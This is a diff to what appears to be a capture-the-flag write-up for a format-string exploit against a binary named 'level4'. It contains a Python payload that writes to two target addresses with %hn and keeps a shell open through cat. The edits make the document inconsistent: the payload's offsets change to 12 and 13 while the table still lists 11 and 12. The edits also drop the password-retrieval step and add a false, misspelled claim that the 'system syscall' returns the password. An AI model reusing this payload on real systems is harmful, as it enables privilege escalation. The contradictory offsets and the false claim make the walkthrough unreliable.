@@ -243,20 +243,18 @@ The payload maps out our parameters sequentially on the stack. The two target ad
 
 | Component | Purpose | Stack Position |
 |---|---|---|
-| `\x12\x98\x04\x08` | High half target address | Offset 11 (`%11$`) |
-| `\x10\x98\x04\x08` | Low half target address | Offset 12 (`%12$`) |
+| `\x12\x98\x04\x08` | High half target address | Offset 11 (`%12$`) |
+| `\x10\x98\x04\x08` | Low half target address | Offset 12 (`%13$`) |
 | `%250c` | Generates 250 characters of padding | N/A |
-| `%11$hn` | Writes cumulative count (258) to offset 11 | Points to High Target |
+| `%11$hn` | Writes cumulative count (258) to index 11 | Points to High Target |
 | `%21570c` | Generates 21,570 additional characters | N/A |
-| `%12$hn` | Writes cumulative count (21828) to offset 12 | Points to Low Target |
+| `%12$hn` | Writes cumulative count (21828) to index 12 | Points to Low Target |
 
 Final payload structure:
 
 ```bash
-(python -c 'print "\x12\x98\x04\x08" + "\x10\x98\x04\x08" + "%250c" + "%11$hn" + "%21570c" + "%12$hn"'; cat) | ./level4
+(python -c 'print "\x12\x98\x04\x08" + "\x10\x98\x04\x08" + "%250c" + "%12$hn" + "%21570c" + "%13$hn"'; cat) | ./level4
 ```
-
-*(Note: If your environment shifted the index positions during padding adjustments, verify whether you need `%11$hn/%12$hn` or `%12$hn/%13$hn` depending on whether an extra padding alignment block was introduced).*
 
 ---
 
@@ -265,15 +263,10 @@ Final payload structure:
 Run the final payload in the terminal interface, maintaining an open standard input stream (`cat`) to interact with any shell spawned by the successful overwrite:
 
 ```bash
-(python -c 'print "\x12\x98\x04\x08" + "\x10\x98\x04\x08" + "%250c" + "%11$hn" + "%21570c" + "%12$hn"'; cat) | ./level4
+(python -c 'print "\x12\x98\x04\x08" + "\x10\x98\x04\x08" + "%250c" + "%12$hn" + "%21570c" + "%13$hn"'; cat) | ./level4
 ```
-## Step 9 – Retrieve Password
+The `system` syscall automaticaly returns pass.
 
-Once privilege escalation is achieved, retrieve the next level password:
-
-```bash
-cat /home/user/level5/.pass
-```
 # Pass
 
 ```text
